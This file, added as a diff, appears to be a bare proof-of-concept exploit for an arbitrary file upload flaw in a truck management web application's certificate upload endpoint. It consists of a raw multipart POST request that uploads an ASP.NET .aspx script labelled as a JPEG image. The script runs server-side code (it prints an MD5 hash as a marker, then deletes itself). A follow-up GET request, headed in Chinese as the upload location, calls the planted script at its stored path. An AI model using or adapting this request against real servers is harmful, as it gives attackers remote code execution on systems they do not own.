@@ -1,0 +1,35 @@
+POST /MsWlTruck/CertUpload HTTP/1.1
+Host:
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64; rv:52.0) Gecko/20100101 Firefox/52.0
+Content-Length: 580
+Accept: */*
+Accept-Encoding: gzip, deflate, br
+Connection: close
+Content-Type: multipart/form-data; boundary=--------------------------dewlibperhk4zgad5dyg
+ 
+----------------------------dewlibperhk4zgad5dyg
+Content-Disposition: form-data; name="file"; filename="9sxujaitgy.aspx"
+Content-Type: image/jpeg
+ 
+<%@Page Language="C#"%>
+<%
+Response.Write(FormsAuthentication.HashPasswordForStoringInConfigFile("123456", "MD5"));
+System.IO.File.Delete(Request.PhysicalPath);
+%>
+----------------------------dewlibperhk4zgad5dyg
+Content-Disposition: form-data; name="TruckNo"
+ 
+1
+----------------------------dewlibperhk4zgad5dyg
+Content-Disposition: form-data; name="Cert_Type"
+ 
+1
+----------------------------dewlibperhk4zgad5dyg--
+ 
+上传定位：
+GET /Areas/TruckMng/CertImages/1/9sxujaitgy_20241118131215_9177.aspx HTTP/1.1
+Host:
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64; rv:52.0) Gecko/20100101 Firefox/52.0
+Accept: */*
+Accept-Encoding: gzip, deflate, br
+Connection: close
